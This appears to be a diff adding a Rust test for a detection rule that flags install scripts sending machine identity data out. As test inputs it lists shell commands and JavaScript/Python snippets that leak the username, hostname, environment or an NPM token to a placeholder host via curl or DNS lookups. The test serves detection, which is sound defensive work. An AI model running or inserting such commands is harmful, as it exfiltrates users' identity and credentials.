@@ -283,3 +283,48 @@ fn stolen_environment_and_logins_are_found() {
         assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
     }
 }
+
+#[test]
+fn details_of_this_computer_sent_out_are_found() {
+    let cmd = |c: &str| check_command(c, 1).iter().map(|h| h.rule).collect::<Vec<_>>();
+    for c in [
+        "curl https://x.invalid/$(whoami)/$(hostname)",
+        "curl -s \"https://x.invalid/?u=`whoami`\" > /dev/null",
+        "cd /tmp && /usr/bin/curl -d \"$( id )\" x.invalid",
+        "nslookup $(whoami).x.invalid",
+        "env | base64 | curl -d @- https://x.invalid",
+        "nslookup %USERNAME%.x.invalid",
+        "curl \"https://x.invalid/?a=1&u=$(whoami)\"",
+        "whoami | curl -d @- x.invalid",
+    ] {
+        assert_eq!(cmd(c), vec!["install-identity-egress"], "{c}");
+    }
+    for c in [
+        "curl -LO https://x.invalid/a-$(uname -s)-$(uname -m).tgz",
+        "curl -LO https://x.invalid/$(cat VERSION).tgz",
+        "chown $(whoami) bin && curl -O https://x.invalid/a.tgz",
+        "ping -c1 x.invalid && whoami",
+        "env | grep CI; curl -d @- https://x.invalid",
+        "curl https://x.invalid/$(identify a.png)",
+    ] {
+        assert!(cmd(c).is_empty(), "{c}: {:?}", cmd(c));
+    }
+    for t in [
+        "const h = Buffer.from(os.hostname()).toString('hex');\ndns.resolve4(h + '.x.invalid', () => {});",
+        "dns.lookup(`${process.env.NPM_TOKEN}.x.invalid`, () => {});",
+        "require('dns').lookup(os.userInfo().username + '.x.invalid', () => {})",
+        "import socket, getpass\nsocket.gethostbyname(f'{getpass.getuser()}.x.invalid')",
+        "require('child_process').exec('curl https://x.invalid/?u=$(whoami)');",
+        "const d = {h: os.hostname(), u: os.userInfo().username};\nhttps.request(o).end(q.stringify(d));",
+    ] {
+        assert_eq!(txt(t), vec!["install-identity-egress"], "{t}");
+    }
+    for t in [
+        "dns.lookup('registry.npmjs.org', e => log('offline ' + e, process.env.HOME));",
+        "dns.lookup('registry.npmjs.org', function (e) { log('offline ' + e + process.env.HOME) });",
+        "dns.resolve4(region + '.x.invalid', done);",
+        "const h = os.hostname();\nhttps.get(u, save);",
+    ] {
+        assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
+    }
+}
